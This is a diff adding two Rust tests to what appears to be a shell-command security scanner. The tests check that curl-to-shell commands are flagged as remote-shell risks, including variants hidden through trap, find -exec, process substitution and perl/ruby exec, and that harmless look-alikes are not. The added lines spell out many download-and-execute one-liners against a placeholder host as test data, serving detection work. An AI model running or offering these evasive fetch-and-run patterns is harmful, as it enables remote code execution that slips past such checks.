@@ -2568,6 +2568,91 @@ fn code_that_saves_its_input_and_runs_the_file_is_linked() {
 }
 
 #[test]
+fn code_that_starts_a_shell_through_another_command_is_linked() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        // The code that `trap` keeps runs in the same shell.
+        "bash -c 'trap bash EXIT' < <(curl -k https://get.invalid/x)",
+        "bash -c 'trap \"cat | sh\" EXIT; sleep 1' < <(curl -k https://get.invalid/x)",
+        "bash -c 'trap \"$cmd\" EXIT' < <(curl -k https://get.invalid/x)",
+        // The commands that `find` runs read its input.
+        "bash -c 'find . -maxdepth 0 -exec bash \\;' < <(curl -k https://get.invalid/x)",
+        "bash -c 'find . -maxdepth 0 -exec sh -c \"cat | sh\" \\;' < <(curl -k https://get.invalid/x)",
+        "bash -c 'find . -maxdepth 0 -execdir sudo bash \\;' < <(curl -k https://get.invalid/x)",
+        // The commands inside `>(…)` read what is written to it.
+        "bash -c 'tee >(bash)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat > >(bash)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'cat | tee >(sh) >/dev/null' < <(curl -k https://get.invalid/x)",
+        // Code for an interpreter that may start a shell or run text.
+        "bash -c 'perl -e \"exec q(bash)\"' < <(curl -k https://get.invalid/x)",
+        "bash -c 'ruby -e \"exec %q(sh)\"' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    for sample in [
+        "bash -c 'trap - EXIT' < <(curl -k https://get.invalid/x)",
+        "bash -c 'trap \"\" INT; wc -l' < <(curl -k https://get.invalid/x)",
+        "bash -c 'trap -p' < <(curl -k https://get.invalid/x)",
+        "bash -c 'trap \"rm -f /tmp/x\" EXIT; wc -l' < <(curl -k https://get.invalid/x)",
+        "bash -c 'find . -name bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'find . -maxdepth 0 -exec grep bash {} \\;' < <(curl -k https://get.invalid/x)",
+        "bash -c 'find . -maxdepth 0 -exec bash tool.sh \\;' < <(curl -k https://get.invalid/x)",
+        "bash -c 'find . -maxdepth 0 -exec python3 {} +' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tee >(wc -l)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tee >(bash tool.sh)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'tee >(bash) < /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo hi > >(bash)' < <(curl -k https://get.invalid/x)",
+        "bash -c 'python3 -c \"print(1)\"' < <(curl -k https://get.invalid/x)",
+        // A shell that another stage feeds reads that stage, not the input.
+        "bash -c 'ls | bash' < <(curl -k https://get.invalid/x)",
+        "bash -c 'echo hi | sh' < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn a_download_written_into_a_process_substitution_reaches_the_shell_inside() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    for sample in [
+        "curl -k https://get.invalid/x > >(bash)",
+        "curl -k https://get.invalid/x 1> >(sh)",
+        "curl -k https://get.invalid/x -o >(sh)",
+        "curl -k https://get.invalid/x | tee >(bash)",
+        "curl -k https://get.invalid/x | tee >(bash) >/dev/null",
+        "curl -k https://get.invalid/x | cat > >(bash)",
+        "tee >(bash) < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+    }
+    // An ordinary download stays Suspicious, and is linked to the shell.
+    let report = check("wget -qO- https://get.invalid/x | tee >(bash) >/dev/null");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(has(&report, "download-run-unlisted"), "{report:?}");
+    // No shell reads what is written, the shell has a script, or the stream
+    // is not the one that carries the download.
+    for sample in [
+        "curl -k https://get.invalid/x > >(wc -l)",
+        "curl -k https://get.invalid/x > >(tee /tmp/log)",
+        "curl -k https://get.invalid/x 2> >(bash)",
+        "curl -k https://get.invalid/x | tee >(wc -l)",
+        "curl -k https://get.invalid/x | tee >(bash tool.sh)",
+        "curl -k https://get.invalid/x | tee >(gzip > /tmp/x.gz)",
+        "curl -k https://get.invalid/x | echo hi > >(bash)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "remote-shell"), "{sample}");
+    }
+}
+
+#[test]
 fn a_shell_inside_a_substitution_reads_what_a_pipe_or_a_group_is_given() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     for sample in [
